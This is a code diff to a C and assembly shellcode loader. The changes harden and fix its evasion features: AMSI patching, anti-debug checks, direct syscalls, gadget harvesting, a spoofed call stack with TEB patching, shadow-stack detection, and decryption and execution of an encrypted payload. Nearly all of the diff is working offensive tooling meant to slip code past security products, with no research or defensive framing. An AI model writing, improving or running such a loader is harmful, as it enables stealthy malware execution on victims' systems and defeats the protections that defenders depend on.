@@ -100,6 +100,20 @@
 #define PROCESS_DEBUG_FLAGS        0x1F
 #define THREAD_HIDE_FROM_DEBUGGER  0x11
 
+/* GetProcessMitigationPolicy — policy IDs (winnt.h PROCESS_MITIGATION_POLICY).
+ * ProcessUserShadowStackPolicy = 15, available on Windows 10 2004+ (Build 19041).
+ * The corresponding struct is a DWORD of flags; bit 0 = EnableUserShadowStack. */
+#define PROCESS_MITIGATION_USS_POLICY_ID 15u
+
+/* ExecuteShellcode lifecycle result codes */
+#define LOADER_OK        0  /* payload ran and returned */
+#define LOADER_EINIT    -1  /* syscall initialisation failed */
+#define LOADER_EUNSAFE  -2  /* anti-debug check failed */
+#define LOADER_EPAYLOAD -3  /* decryption / validation failed */
+#define LOADER_ESTACK   -4  /* fake-stack allocation failed */
+#define LOADER_EPROT    -5  /* NtProtect on payload area failed */
+#define LOADER_ECLEAN   -6  /* cleanup had non-fatal write-back failures */
+
 /* x64 CONTEXT — abbreviated to the fields we read */
 typedef struct {
     u64 P1Home, P2Home, P3Home, P4Home, P5Home, P6Home;
@@ -372,8 +386,25 @@ __asm__(
     "    push r13\n"
     "    push r14\n"
     "    push r15\n"
+    /* XMM6-XMM15 are nonvolatile under the Windows x64 ABI.
+     * Save them before switching stacks so the payload cannot corrupt them.
+     * movdqu is used (not movaps) because RSP may not be 16-byte aligned here. */
+    "    sub  rsp, 0xA0\n"
+    "    movdqu [rsp+0x00], xmm6\n"
+    "    movdqu [rsp+0x10], xmm7\n"
+    "    movdqu [rsp+0x20], xmm8\n"
+    "    movdqu [rsp+0x30], xmm9\n"
+    "    movdqu [rsp+0x40], xmm10\n"
+    "    movdqu [rsp+0x50], xmm11\n"
+    "    movdqu [rsp+0x60], xmm12\n"
+    "    movdqu [rsp+0x70], xmm13\n"
+    "    movdqu [rsp+0x80], xmm14\n"
+    "    movdqu [rsp+0x90], xmm15\n"
     "    mov  r11, rcx\n"
     "    mov  qword ptr [rip + g_RealRsp], rsp\n"
+    /* rdx = fs->rsp = frameBase (16-byte aligned).
+     * CALL site RSP = frameBase (16n): satisfies the ABI requirement.
+     * Payload entry RSP = frameBase-8 (16n-8): standard ABI entry alignment. */
     "    mov  rsp, rdx\n"
     "    lea  rbp, [rsp + 0x20]\n"
     "    xor  ecx, ecx\n"
@@ -381,12 +412,21 @@ __asm__(
     "    xor  r8d, r8d\n"
     "    xor  r9d, r9d\n"
     "    xor  r10d, r10d\n"
-    "    lea  rax, [rip + .Lsc_ret]\n"
-    "    mov  qword ptr [rsp - 16], rax\n"
     "    call r11\n"
     ".Lsc_ret:\n"
     "    mov  qword ptr [rip + g_ScReturn], rax\n"
     "    mov  rsp, qword ptr [rip + g_RealRsp]\n"
+    "    movdqu xmm6,  [rsp+0x00]\n"
+    "    movdqu xmm7,  [rsp+0x10]\n"
+    "    movdqu xmm8,  [rsp+0x20]\n"
+    "    movdqu xmm9,  [rsp+0x30]\n"
+    "    movdqu xmm10, [rsp+0x40]\n"
+    "    movdqu xmm11, [rsp+0x50]\n"
+    "    movdqu xmm12, [rsp+0x60]\n"
+    "    movdqu xmm13, [rsp+0x70]\n"
+    "    movdqu xmm14, [rsp+0x80]\n"
+    "    movdqu xmm15, [rsp+0x90]\n"
+    "    add  rsp, 0xA0\n"
     "    pop  r15\n"
     "    pop  r14\n"
     "    pop  r13\n"
@@ -417,12 +457,16 @@ static DWORD CollectStubGadgets(ptr module, ptr* out, DWORD max) {
     MY_NT_HEADERS* nt;
     MY_SECTION_HEADER* s;
     DWORD i, found = 0;
+    DWORD img_size;
 
     if (!module || !out || !max) return 0;
     dos = (MY_DOS_HEADER*)module;
     if (dos->e_magic != MY_DOS_SIGNATURE) return 0;
+    if (dos->e_lfanew < (i32)sizeof(MY_DOS_HEADER) || dos->e_lfanew > 0x10000) return 0;
     nt = (MY_NT_HEADERS*)((u8*)module + dos->e_lfanew);
     if (nt->Signature != MY_NT_SIGNATURE) return 0;
+    img_size = nt->OptionalHeader.SizeOfImage;
+    if (!img_size) return 0;
     s = (MY_SECTION_HEADER*)((u8*)nt + sizeof(u32) + sizeof(MY_FILE_HEADER) +
                              nt->FileHeader.SizeOfOptionalHeader);
 
@@ -430,6 +474,8 @@ static DWORD CollectStubGadgets(ptr module, ptr* out, DWORD max) {
         u8 *start, *end, *p;
         if (!(s->Characteristics & MY_SCN_MEM_EXECUTE)) continue;
         if (!s->VirtualSize) continue;
+        if (s->VirtualAddress == 0 || s->VirtualAddress >= img_size) continue;
+        if (s->VirtualSize > img_size - s->VirtualAddress) continue;
         start = (u8*)module + s->VirtualAddress;
         end   = start + s->VirtualSize;
         p = start;
@@ -452,12 +498,16 @@ static DWORD CollectRetGadgets(ptr module, ptr* out, DWORD max, int strict) {
     MY_NT_HEADERS* nt;
     MY_SECTION_HEADER* s;
     DWORD i, found = 0;
+    DWORD img_size;
 
     if (!module || !out || !max) return 0;
     dos = (MY_DOS_HEADER*)module;
     if (dos->e_magic != MY_DOS_SIGNATURE) return 0;
+    if (dos->e_lfanew < (i32)sizeof(MY_DOS_HEADER) || dos->e_lfanew > 0x10000) return 0;
     nt = (MY_NT_HEADERS*)((u8*)module + dos->e_lfanew);
     if (nt->Signature != MY_NT_SIGNATURE) return 0;
+    img_size = nt->OptionalHeader.SizeOfImage;
+    if (!img_size) return 0;
     s = (MY_SECTION_HEADER*)((u8*)nt + sizeof(u32) + sizeof(MY_FILE_HEADER) +
                              nt->FileHeader.SizeOfOptionalHeader);
 
@@ -467,6 +517,8 @@ static DWORD CollectRetGadgets(ptr module, ptr* out, DWORD max, int strict) {
         int prevLen = 0, run = 0;
         if (!(s->Characteristics & MY_SCN_MEM_EXECUTE)) continue;
         if (!s->VirtualSize) continue;
+        if (s->VirtualAddress == 0 || s->VirtualAddress >= img_size) continue;
+        if (s->VirtualSize > img_size - s->VirtualAddress) continue;
         start = (u8*)module + s->VirtualAddress;
         end   = start + s->VirtualSize;
         p = start;
@@ -656,6 +708,7 @@ static int CheckImageIntegrity(void) {
     if (!base) return 1;
     dos = (MY_DOS_HEADER*)base;
     if (dos->e_magic != MY_DOS_SIGNATURE) return 1;
+    if (dos->e_lfanew < (i32)sizeof(MY_DOS_HEADER) || dos->e_lfanew > 0x10000) return 1;
     nt = (MY_NT_HEADERS*)((u8*)base + dos->e_lfanew);
     if (nt->Signature != MY_NT_SIGNATURE) return 1;
     if (nt->OptionalHeader.AddressOfEntryPoint >= nt->OptionalHeader.SizeOfImage) return 1;
@@ -700,8 +753,12 @@ static int ApplyPatch(ptr target, const u8* patch, u32 len) {
     usize delta, size;
     ULONG old = 0, restore = 0;
     usize written = 0;
+    u8 saved[8];
 
     if (g_PatchCount >= MAX_PATCHES || len > 8) return 0;
+
+    /* Capture originals BEFORE any write so RevertPatches can restore them. */
+    CopyBuf(saved, (const u8*)target, len);
 
     /*
      * Write first and only fall back to opening the page up.
@@ -716,7 +773,7 @@ static int ApplyPatch(ptr target, const u8* patch, u32 len) {
         PATCH_REC* r = &g_Patches[g_PatchCount++];
         r->addr = target;
         r->len  = len;
-        CopyBuf(r->orig, (const u8*)target, len);
+        CopyBuf(r->orig, saved, len);
         return 1;
     }
 
@@ -734,17 +791,19 @@ static int ApplyPatch(ptr target, const u8* patch, u32 len) {
         PATCH_REC* r = &g_Patches[g_PatchCount++];
         r->addr = target;
         r->len  = len;
-        CopyBuf(r->orig, (const u8*)target, len);
+        CopyBuf(r->orig, saved, len);
     }
     return 1;
 }
 
-static void RevertPatches(void) {
+/* Returns the number of patches that could not be reverted (0 = clean). */
+static int RevertPatches(void) {
     DWORD i;
+    int failed = 0;
     for (i = 0; i < g_PatchCount; i++) {
         PATCH_REC* r = &g_Patches[i];
         usize written = 0;
-        if (NT_SUCCESS(NtWriteVm(r->addr, (ptr)r->orig, r->len, &written)))
+        if (NT_SUCCESS(NtWriteVm(r->addr, (ptr)r->orig, r->len, &written)) && written == r->len)
             continue;
         {
             const usize pageSize = 0x1000;
@@ -752,12 +811,15 @@ static void RevertPatches(void) {
             usize delta = (usize)((u8*)r->addr - (u8*)page);
             usize size = delta + r->len;
             ULONG old = 0, restore = 0;
-            if (!NT_SUCCESS(NtProtect(&page, &size, PAGE_EXECUTE_RW, &old))) continue;
-            if (NT_SUCCESS(NtWriteVm(r->addr, (ptr)r->orig, r->len, &written)))
-                NtProtect(&page, &size, old, &restore);
+            if (!NT_SUCCESS(NtProtect(&page, &size, PAGE_EXECUTE_RW, &old))) { failed++; continue; }
+            written = 0;
+            if (!NT_SUCCESS(NtWriteVm(r->addr, (ptr)r->orig, r->len, &written)) || written != r->len)
+                failed++;
+            NtProtect(&page, &size, old, &restore);
         }
     }
     g_PatchCount = 0;
+    return failed;
 }
 
 static int PatchAmsi(void) {
@@ -824,24 +886,32 @@ typedef struct {
 static ptr PickExport(ptr module, u32 index) {
     MY_DOS_HEADER* dos;
     MY_NT_HEADERS* nt;
-    DWORD expRva;
+    DWORD expRva, img_size;
     MY_EXPORT_DIRECTORY* ed;
     DWORD* fa;
     DWORD i, count;
     if (!module) return 0;
     dos = (MY_DOS_HEADER*)module;
     if (dos->e_magic != MY_DOS_SIGNATURE) return 0;
+    if (dos->e_lfanew < (i32)sizeof(MY_DOS_HEADER) || dos->e_lfanew > 0x10000) return 0;
     nt = (MY_NT_HEADERS*)((u8*)module + dos->e_lfanew);
     if (nt->Signature != MY_NT_SIGNATURE) return 0;
+    img_size = nt->OptionalHeader.SizeOfImage;
+    if (!img_size) return 0;
     expRva = nt->OptionalHeader.DataDirectory[MY_DIRECTORY_ENTRY_EXPORT].VirtualAddress;
-    if (!expRva) return 0;
+    if (!expRva || expRva >= img_size) return 0;
+    if (expRva + (DWORD)sizeof(MY_EXPORT_DIRECTORY) > img_size) return 0;
     ed = (MY_EXPORT_DIRECTORY*)((u8*)module + expRva);
     if (!ed->NumberOfFunctions) return 0;
-    fa = (DWORD*)((u8*)module + ed->AddressOfFunctions);
+    if (ed->AddressOfFunctions == 0 || ed->AddressOfFunctions >= img_size) return 0;
+    /* clamp count to what actually fits in the image */
     count = ed->NumberOfFunctions;
+    if ((usize)count > (img_size - ed->AddressOfFunctions) / sizeof(DWORD))
+        count = (DWORD)((img_size - ed->AddressOfFunctions) / sizeof(DWORD));
+    fa = (DWORD*)((u8*)module + ed->AddressOfFunctions);
     for (i = 0; i < count; i++) {
         u32 rva = fa[i];
-        if (!rva) continue;
+        if (!rva || rva >= img_size) continue;
         if (index == 0) return (ptr)((u8*)module + rva);
         index--;
     }
@@ -948,7 +1018,10 @@ static int BuildFakeStack(FAKE_STACK* fs) {
     fs->region     = region;
     fs->size       = size;
     fs->inImage    = 0;
-    fs->rsp        = (ptr)(frameBase + 8);
+    /* frameBase is 16-byte aligned (chainTop aligned, stride a multiple of 16).
+     * rsp = frameBase makes the CALL site 16n-aligned as the ABI requires.
+     * The payload entry RSP = frameBase-8 (16n-8), standard for a called function. */
+    fs->rsp        = (ptr)frameBase;
     fs->stackLimit = (u64)region;
     fs->stackBase  = (u64)(region + size);
     return 1;
@@ -1202,19 +1275,26 @@ static int InitSyscalls(void) {
 
 static int ShadowStackLikely(void) {
     ptr fn = g_hKernel32 ? resolve_function(g_hKernel32, HashName(NAME_MITPOLICY)) : 0;
-    u64 policy[8];
+    u32 policy = 0;
+    BOOL ok;
     if (!fn) return 0;
-    ZeroBuf((volatile u8*)policy, sizeof(policy));
+    /*
+     * GetProcessMitigationPolicy(HANDLE, PROCESS_MITIGATION_POLICY, PVOID, SIZE_T)
+     *
+     * ProcessUserShadowStackPolicy = 15.  Available on Windows 10 2004+ (Build 19041).
+     * The output struct is a DWORD of flags: bit 0 = EnableUserShadowStack.
+     *
+     * On failure (API not supported, or any other reason) we return 0 — the
+     * absence of a confirmed shadow stack does not mean it is definitely absent.
+     */
     {
-        typedef BOOL (*fn_gpmp)(DWORD, ptr, DWORD);
-        if (!((fn_gpmp)fn)(1, policy, sizeof(policy))) return 0;
+        typedef BOOL (*fn_gpmp)(ptr, DWORD, ptr, DWORD);
+        ok = ((fn_gpmp)fn)((ptr)(usize)-1,
+                           PROCESS_MITIGATION_USS_POLICY_ID,
+                           &policy, (DWORD)sizeof(policy));
     }
-    {
-        ULONG bits = (ULONG)policy[1];
-        if (bits & (1u << 3)) return 1;
-        if (bits & (1u << 4)) return 1;
-    }
-    return 0;
+    if (!ok) return 0;
+    return (policy & 1u) ? 1 : 0;
 }
 
 int ExecuteShellcode(u8* encShellcode, usize encLen) {
@@ -1229,8 +1309,9 @@ int ExecuteShellcode(u8* encShellcode, usize encLen) {
     ZeroBuf((volatile u8*)decoys, sizeof(decoys));
     ZeroBuf((volatile u8*)&fs, sizeof(fs));
 
+    /* — Initialisation — */
     TRACE("initialising");
-    if (!InitSyscalls()) { TRACE("init failed"); return -1; }
+    if (!InitSyscalls()) { TRACE("init failed"); return LOADER_EINIT; }
 
     if (ShadowStackLikely()) {
         g_NoSpoof = 1;
@@ -1254,18 +1335,20 @@ int ExecuteShellcode(u8* encShellcode, usize encLen) {
 #endif
     }
 
+    /* — Validation — */
     if (!g_Quiet) {
         TRACE("anti-debug checks");
-        if (!IsSafeToExecute()) { TRACE("not safe"); result = -2; goto cleanup; }
+        if (!IsSafeToExecute()) { TRACE("not safe"); result = LOADER_EUNSAFE; goto cleanup; }
     }
 
 #if ALLOW_DECOYS
     CreateDecoys(decoys, encLen, encShellcode, encLen);
 #endif
 
+    /* — Configuration / decryption — */
     if (!DecryptPayload(encShellcode, encLen, g_PayloadArea, sizeof(g_PayloadArea), &payloadLen)) {
         TRACE("decryption failed");
-        result = -3;
+        result = LOADER_EPAYLOAD;
         goto cleanup;
     }
     payload = g_PayloadArea;
@@ -1273,7 +1356,7 @@ int ExecuteShellcode(u8* encShellcode, usize encLen) {
 
     ZeroBuf((volatile u8*)encShellcode, encLen);
 
-    if (!BuildFakeStack(&fs)) { TRACE("fake stack failed"); result = -5; goto cleanup; }
+    if (!BuildFakeStack(&fs)) { TRACE("fake stack failed"); result = LOADER_ESTACK; goto cleanup; }
     TRACE("fake stack at %p (%llu bytes)", fs.rsp, (unsigned long long)fs.size);
 
     {
@@ -1282,7 +1365,7 @@ int ExecuteShellcode(u8* encShellcode, usize encLen) {
         ULONG old = 0;
         if (!NT_SUCCESS(NtProtect(&b, &s, PAGE_EXECUTE_READ, &old))) {
             TRACE("NtProtect on the payload failed");
-            result = -6;
+            result = LOADER_EPROT;
             goto cleanup;
         }
     }
@@ -1290,15 +1373,17 @@ int ExecuteShellcode(u8* encShellcode, usize encLen) {
     ApplyTebStack(&fs, &savedBase, &savedLimit);
     tebPatched = 1;
 
+    /* — Execution — */
     TRACE("running the payload");
     g_ScReturn = 0;
     CallShellcodeFakeStack(payload, fs.rsp);
     TRACE("payload returned");
 
 cleanup:
+    /* — Cleanup — */
     if (tebPatched) RestoreTebStack(savedBase, savedLimit);
 
-    RevertPatches();
+    if (RevertPatches() && result == LOADER_OK) result = LOADER_ECLEAN;
 
     g_RealRsp = 0;
     g_RetGadget = 0;
